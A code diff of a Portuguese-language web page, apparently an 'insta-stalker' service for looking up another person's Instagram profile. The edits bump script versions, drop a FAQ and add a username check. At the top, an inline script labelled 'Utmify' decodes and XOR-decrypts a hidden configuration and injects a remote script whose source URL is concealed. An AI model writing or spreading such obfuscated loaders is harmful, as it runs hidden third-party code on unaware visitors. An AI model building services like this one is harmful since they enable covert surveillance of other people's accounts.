@@ -14,9 +14,9 @@
     <!-- Utmify -->
     <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
     <!-- Meta Pixel (public config) -->
-    <script src="js/pixel-loader.js?v=28"></script>
+    <script src="js/pixel-loader.js?v=30"></script>
     <!-- Instagram data API (backend proxy) -->
-    <script src="js/instagram-api.js?v=34"></script>
+    <script src="js/instagram-api.js?v=36"></script>
 
     <style>
         .hero-visual {
@@ -197,12 +197,6 @@
         </div>
     </div>
 
-    <!-- FAQ -->
-    <div class="card">
-        <div class="card-title">Precisa de ajuda? 🤔</div>
-        <div id="faq"></div>
-    </div>
-
     <div class="center muted" style="font-size:12px;margin-top:8px;">
         <a href="/insta-stalker/shared/legal/terms-pt.html" style="color:var(--text-faint);text-decoration:none;margin:0 8px;">Termos de uso</a>
         ·
@@ -376,6 +370,13 @@
             setTimeout(function () { w.classList.remove('shake'); }, 450);
             return;
         }
+        if (/\s/.test(username)) {
+            show('loadOverlay');
+            el('loadTitle').textContent = 'Isso é um nome, não um usuário';
+            el('loadSub').textContent = 'A busca só aceita o @ do Instagram, sem espaço. Em vez de Maria Silva, tente maria.silva.';
+            setTimeout(function () { hide('loadOverlay'); el('loadTitle').textContent = 'Conectando com o Instagram…'; el('loadSub').textContent = 'Localizando o perfil'; }, 5500);
+            return;
+        }
         show('loadOverlay');
         try {
             var profile = await IG.fetchProfileByUsername(username);
@@ -503,24 +504,6 @@
     el('confirmYes').addEventListener('click', confirmYes);
     el('confirmNo').addEventListener('click', function () { hide('confirmOverlay'); el('username').focus(); });
 
-    /* ---------------- FAQ ---------------- */
-    var FAQ = [
-        ['Como encontro o @ exato da pessoa?', 'Abra o perfil dela no Instagram e copie o nome que est\u00e1 logo abaixo da foto (o que come\u00e7a com @). Cole aqui sem espa\u00e7os.'],
-        ['Por que \u00e9 melhor sair do navegador do Instagram?', 'O navegador dentro do app pode bloquear parte da an\u00e1lise. Para o melhor resultado, abra esta p\u00e1gina no Safari ou Chrome.'],
-        ['Estou no Instagram \u2014 como abro em outro navegador?', 'Toque nos tr\u00eas pontinhos do canto superior e escolha \u201cAbrir no navegador\u201d, depois cole o link.'],
-        ['Preciso mesmo digitar o @ exatamente?', 'Sim. Uma \u00fanica letra errada aponta para outro perfil, e voc\u00ea s\u00f3 tem uma an\u00e1lise gr\u00e1tis.'],
-        ['Posso fechar e voltar mais tarde?', 'Sua an\u00e1lise fica salva neste dispositivo por tempo limitado, assim voc\u00ea pode retomar de onde parou.']
-    ];
-    (function renderFaq() {
-        var host = el('faq');
-        FAQ.forEach(function (row) {
-            var item = document.createElement('div');
-            item.className = 'faq-item';
-            item.innerHTML = '<div class="faq-q">' + row[0] + '<span class="faq-ic">+</span></div><div class="faq-a">' + row[1] + '</div>';
-            item.querySelector('.faq-q').addEventListener('click', function () { item.classList.toggle('open'); });
-            host.appendChild(item);
-        });
-    })();
 })();
 </script>
 <script>
